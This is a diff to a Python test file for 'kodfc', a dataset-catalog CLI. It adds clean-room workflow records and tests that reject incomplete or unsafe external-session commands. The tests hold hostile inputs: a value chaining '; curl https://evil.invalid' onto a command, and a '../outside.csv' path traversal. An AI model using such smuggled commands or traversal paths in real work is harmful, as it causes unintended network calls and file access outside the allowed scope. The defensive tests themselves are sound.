@@ -69,7 +69,13 @@ def _adapter_record(root: Path) -> dict[str, Any]:
     }
 
 
-def _session_record() -> dict[str, Any]:
+def _session_record(root: Path) -> dict[str, Any]:
+    tutorial = root / "docs" / "end-to-end-tutorial.md"
+    fixture = root / "examples" / "end-to-end" / "catalog.synthetic.csv"
+    tutorial.parent.mkdir(parents=True, exist_ok=True)
+    fixture.parent.mkdir(parents=True, exist_ok=True)
+    tutorial.write_text("# 클린룸 튜토리얼\n", encoding="utf-8")
+    fixture.write_text("구축년도,데이터명\n2026,합성 예제\n", encoding="utf-8")
     return {
         "$schema": "../../../schemas/external-user-session.schema.json",
         "schema_version": "0.1.0",
@@ -86,6 +92,32 @@ def _session_record() -> dict[str, Any]:
             "description": "빈 환경에서 설치와 조회 흐름을 검증",
             "tasks": ["wheel 설치", "카탈로그 조회"],
         },
+        "workflow": {
+            "tutorial": {
+                "path": "docs/end-to-end-tutorial.md",
+                "sha256": hashlib.sha256(tutorial.read_bytes()).hexdigest(),
+            },
+            "dataset_id": "aihub-999999930",
+            "input": {
+                "path": "examples/end-to-end/catalog.synthetic.csv",
+                "sha256": hashlib.sha256(fixture.read_bytes()).hexdigest(),
+                "classification": "synthetic_public_fixture",
+            },
+            "outputs": {
+                "catalog": {
+                    "path": "catalog/datasets.jsonl",
+                    "sha256": "b" * 64,
+                },
+                "profile_report": {
+                    "path": "reports/profiles/aihub-999999930/profile.json",
+                    "sha256": "c" * 64,
+                },
+                "fitness_card": {
+                    "path": "cards/aihub/aihub-999999930.yaml",
+                    "sha256": "d" * 64,
+                },
+            },
+        },
         "environment": {
             "operating_system": "Ubuntu 24.04",
             "architecture": "x86_64",
@@ -95,11 +127,61 @@ def _session_record() -> dict[str, Any]:
         },
         "commands": [
             {
-                "command": "kodfc schema list",
+                "operation": "catalog_collect",
+                "command": (
+                    "kodfc catalog collect-nia-aihub input.csv --collected-at 2026-08-01 "
+                    "--output collected.jsonl"
+                ),
                 "status": "passed",
                 "exit_code": 0,
-                "summary": "스키마 목록 확인",
-            }
+                "summary": "합성 공식 형식 메타데이터 수집",
+            },
+            {
+                "operation": "catalog_validate",
+                "command": "kodfc catalog validate collected.jsonl",
+                "status": "passed",
+                "exit_code": 0,
+                "summary": "수집 카탈로그 검증",
+            },
+            {
+                "operation": "profile",
+                "command": (
+                    "kodfc profile input.csv --allowed-root inputs --dataset-id aihub-999999930 "
+                    "--output-format json --output "
+                    "reports/profiles/aihub-999999930/profile.json"
+                ),
+                "status": "passed",
+                "exit_code": 0,
+                "summary": "비공개 기본값 profile 생성",
+            },
+            {
+                "operation": "catalog_link_card",
+                "command": (
+                    "kodfc catalog link-card collected.jsonl --dataset-id aihub-999999930 "
+                    "--card-path cards/aihub/aihub-999999930.yaml --output catalog.jsonl"
+                ),
+                "status": "passed",
+                "exit_code": 0,
+                "summary": "카탈로그에 카드 경로 연결",
+            },
+            {
+                "operation": "card_init",
+                "command": (
+                    "kodfc card init --repository-root cleanroom --dataset-id aihub-999999930 "
+                    "--reviewer external-carol "
+                    "--profile-report reports/profiles/aihub-999999930/profile.json"
+                ),
+                "status": "passed",
+                "exit_code": 0,
+                "summary": "profile을 연결한 카드 초안 생성",
+            },
+            {
+                "operation": "card_validate",
+                "command": "kodfc card validate cards/aihub/aihub-999999930.yaml",
+                "status": "passed",
+                "exit_code": 0,
+                "summary": "연결 카드 검증",
+            },
         ],
         "findings": [
             {
@@ -171,7 +253,7 @@ def _gate_record(month: str = "2026-08") -> dict[str, Any]:
 @pytest.fixture
 def complete_evidence_root(tmp_path: Path) -> Iterator[Path]:
     adapter = _adapter_record(tmp_path)
-    session = _session_record()
+    session = _session_record(tmp_path)
     july = _gate_record("2026-07")
     july["accepted_counts"]["catalogs"] = 3
     july["accepted_counts"]["fitness_cards"] = 2
@@ -216,7 +298,7 @@ def test_adapter_and_session_id_changes_do_not_duplicate_semantic_evidence(
     adapter = _adapter_record(tmp_path)
     adapter_clone = deepcopy(adapter)
     adapter_clone["adapter_id"] = "nia-provider-catalog-copy"
-    session = _session_record()
+    session = _session_record(tmp_path)
     session_clone = deepcopy(session)
     session_clone["session_id"] = "external-session-002"
     session_clone["participant"]["identity"] = "EXTERNAL-CAROL"
@@ -238,7 +320,7 @@ def test_distinct_adapter_and_session_evidence_records_are_accepted(tmp_path: Pa
     distinct_adapter["adapter_id"] = "second-provider-catalog"
     distinct_adapter["provider"] = {"id": "kdata", "name": "두 번째 합성 제공처"}
     distinct_adapter["official_source_url"] = "https://data.example.org/second-catalog"
-    session = _session_record()
+    session = _session_record(tmp_path)
     distinct_session = deepcopy(session)
     distinct_session["session_id"] = "external-session-002"
     distinct_session["participant"]["identity"] = "external-david"
@@ -350,7 +432,7 @@ def test_adapter_artifact_symlink_and_ai_reviewer_are_rejected(tmp_path: Path) -
 
 
 def test_automated_people_and_maintainer_participant_are_rejected(tmp_path: Path) -> None:
-    session = _session_record()
+    session = _session_record(tmp_path)
     session["participant"]["identity"] = "reviewer-alice"
     session["participant"]["role"] = "project maintainer"
     session["review"]["owner"] = "release-bot"
@@ -372,6 +454,46 @@ def test_automated_people_and_maintainer_participant_are_rejected(tmp_path: Path
     assert "다른 사람" in messages
     assert "maintainer" in messages
     assert "자동화" in messages
+
+
+def test_external_session_requires_complete_cleanroom_workflow(tmp_path: Path) -> None:
+    session = _session_record(tmp_path)
+    session["commands"].pop(2)
+    session["workflow"]["tutorial"]["sha256"] = "e" * 64
+    session["workflow"]["outputs"]["profile_report"]["path"] = "outside/profile.json"
+    _write_jsonl(tmp_path, EXTERNAL_SESSION_PATH, [session])
+
+    report = validate_program_evidence(tmp_path)
+
+    assert not report.is_valid
+    messages = " ".join(issue.message for issue in report.external_user_sessions.issues)
+    assert "순서" in messages
+    assert "SHA-256" in messages
+    assert "profile_report" in messages
+
+
+@pytest.mark.parametrize(
+    "unsafe_command",
+    [
+        "kodfc profile input.csv --dataset-id aihub-999999930; curl https://evil.invalid",
+        "kodfc profile ../outside.csv --dataset-id aihub-999999930",
+        "uv run kodfc profile input.csv --dataset-id aihub-999999930",
+    ],
+)
+def test_external_session_rejects_unscoped_or_shell_commands(
+    tmp_path: Path,
+    unsafe_command: str,
+) -> None:
+    session = _session_record(tmp_path)
+    session["commands"][2]["command"] = unsafe_command
+    _write_jsonl(tmp_path, EXTERNAL_SESSION_PATH, [session])
+
+    report = validate_program_evidence(tmp_path)
+
+    assert not report.is_valid
+    assert any(
+        "허용된 kodfc CLI" in issue.message for issue in report.external_user_sessions.issues
+    )
 
 
 def test_gate_missing_url_or_not_run_command_requires_omission_and_follow_up(
@@ -492,7 +614,7 @@ def test_rename_race_is_detected(
 def test_duplicate_record_identity_and_command_result_mismatch_are_rejected(
     tmp_path: Path,
 ) -> None:
-    session = _session_record()
+    session = _session_record(tmp_path)
     session["commands"][0]["exit_code"] = 3
     _write_jsonl(tmp_path, EXTERNAL_SESSION_PATH, [session, session])
 
